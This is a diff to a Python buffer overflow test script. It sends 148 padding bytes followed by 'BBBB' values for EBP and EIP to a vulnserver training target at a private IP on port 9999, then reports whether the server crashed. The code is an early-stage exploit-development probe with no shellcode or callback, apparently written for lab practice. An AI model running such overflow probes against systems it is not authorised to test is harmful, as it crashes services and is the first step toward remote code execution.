@@ -1,14 +1,21 @@
 #!/usr/bin/python3
-import sys, socket
+import socket
 
-shellcode = b"A" * 152 + b"B" * 4
- 
-try: 
-    soc = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-    soc.connect(('10.10.1.129', 9999))
-    pyload = shellcode
-    soc.send(pyload)
-    soc.close()
+TARGET_IP   = '10.10.4.64'  # Your vulnserver IP
+TARGET_PORT = 9999          # Your vulnserver Port
+
+# FULL EIP OVERWRITE: 148 padding + BBBB (EBP) + BBBB (EIP)
+payload = b"A" * 148 + b"BBBB" + b"BBBB"  
+
+print("=== FINAL EIP CONTROL TEST ===")
+print(f"Sending: 148 A's + BBBB(EBP) + BBBB(EIP)")
+s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+s.settimeout(5)
+s.connect((TARGET_IP, TARGET_PORT))
+s.send(payload)
+try:
+    s.recv(1024)
+    print("No crash - Offset wrong")
 except:
-    print("Error: Unable to establish connection with Server")
-    sys.exit()
+    print("SERVER CRASHED - CHECK EIP!")
+s.close()
